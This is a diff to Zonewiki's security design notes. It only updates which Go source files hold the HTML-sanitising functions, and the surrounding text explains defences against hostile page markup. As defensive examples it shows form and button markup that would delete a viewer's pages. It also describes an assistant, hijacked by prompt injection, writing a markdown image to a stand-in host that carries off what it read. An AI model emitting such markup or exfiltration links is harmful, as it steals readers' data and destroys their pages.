@@ -944,7 +944,7 @@ This holds in the editor's and search's previews and the task cards' notes and c
 
 ### No form in a page posts to Zonewiki
 
-A form in a page is defused (`defuseHTML` in `go/internal/render/markdown.go`).
+A form in a page is defused (`defuseHTML` in `go/internal/render/rawhtml.go`).
 A post from it to Zonewiki is same-origin, so the Origin check lets it through.
 One click on a page another user wrote, or an assistant that read a prompt injection, would then delete or overwrite the viewer's pages: `<form method=post action="/delete/…">`, or a `<button formaction=…>` or `<button form=…>` borrowing one of Zonewiki's own forms.
 
@@ -966,7 +966,7 @@ The sections below close the other ways to the same click.
 Raw HTML can leave a tag open, and what is rendered next can be plain text: an item of a tight list, after `<pre></pre><iframe`.
 A browser read that text as the tag's attributes, a `srcdoc` with a form in it among them, which none of the rules below had seen.
 
-So raw HTML is followed by `<!--"'>-->` (`endTags` in `go/internal/render/markdown.go`): it ends an open tag, whatever quote it is open in, and is a comment otherwise.
+So raw HTML is followed by `<!--"'>-->` (`endTags` in `go/internal/render/rawhtml.go`): it ends an open tag, whatever quote it is open in, and is a comment otherwise.
 Raw HTML whose every tag is plainly whole (`wholeTagsRE`) gets nothing.
 
 #### An iframe's srcdoc is renamed
@@ -1022,7 +1022,7 @@ A page's writer can lay an embedded task's checkbox under a click by styling: th
 Zonewiki's scripts find their elements by id (`getElementById`), and the browser makes globals of names (`window.katex`).
 So an element in a page that came first with one of Zonewiki's ids would stand in for Zonewiki's: a `<data id="task-edit-id" value="…">` would aim the task dialog's save at another task.
 
-So in a page's raw HTML, and in task descriptions and comments, every `id` and `name` gets `user-content-` in front (`idRE` in `go/internal/render/markdown.go`).
+So in a page's raw HTML, and in task descriptions and comments, every `id` and `name` gets `user-content-` in front (`idRE` in `go/internal/render/rawhtml.go`).
 That holds wherever the name stands on its own before `=` (after HTML's whitespace, a `/` or a quote), so not `?id=` in a URL or `data-id=`, as `ping` is found.
 A diagram's labels have none (A diagram makes no form either, above).
 A `#link` to one finds it all the same (`hashTarget` in `js/util.js`).
@@ -1088,7 +1088,7 @@ An image, frame, stylesheet or font on another host is a request whose address t
 An assistant that read a prompt injection writes `![](https://elsewhere.example/?<what it read>)`, and the reader's browser delivers it on opening the page.
 A frame from elsewhere can show a sign-in form that isn't Zonewiki's.
 
-- **A markdown image on another host is shown as a link to it** (`blockedImage` in `go/internal/render/markdown.go`: `<a class="external-image">` with the alt text, or the address), not as a broken image.
+- **A markdown image on another host is shown as a link to it** (`blockedImage` in `go/internal/render/links.go`: `<a class="external-image">` with the alt text, or the address), not as a broken image.
   Raw HTML naming another host is just not loaded.
 - **Inline styles stay** (a page's own `style=`, KaTeX's, Mermaid's): a `url()` in one is an image, so under `img-src`.
 - **`<link>` in a page's raw HTML shows as text** (`defusedTagRE`): `rel=dns-prefetch` makes the browser look a host name up, which no policy stops.
@@ -1123,7 +1123,7 @@ What it is answered with depends on what the browser says it wants (`Sec-Fetch-D
   A `<style>` can make the frame's width hang on a name in the reader's view (a private page that links there), which the file's script read and sent out; and the file could take the focus, and with it what the reader typed in Zonewiki's fields.
   The view has no text of a writer's, no name of the reader's and no field.
   A page can leave its address out of a frame's request (`referrerpolicy`), but not name another, and no page can frame the view.
-- **No frame loads lazily**: a raw `loading` attribute is renamed (`lazyRE` in `go/internal/render/markdown.go`), as a page's style would decide whether the frame loads, and WebKit's `preconnect` (below) would tell it.
+- **No frame loads lazily**: a raw `loading` attribute is renamed (`lazyRE` in `go/internal/render/rawhtml.go`), as a page's style would decide whether the frame loads, and WebKit's `preconnect` (below) would tell it.
 - **Never `allow-same-origin`**: the file has an origin of its own, so it reads neither the page around it nor the cookies or the storage, and `connect-src` lets it ask Zonewiki nothing.
   Nor `allow-top-navigation`, `allow-popups`, `allow-forms`, `allow-modals` or `allow-downloads`.
 - **The frame goes nowhere else** by the `frame-src` of the page around it, which the file's own policy can't say.
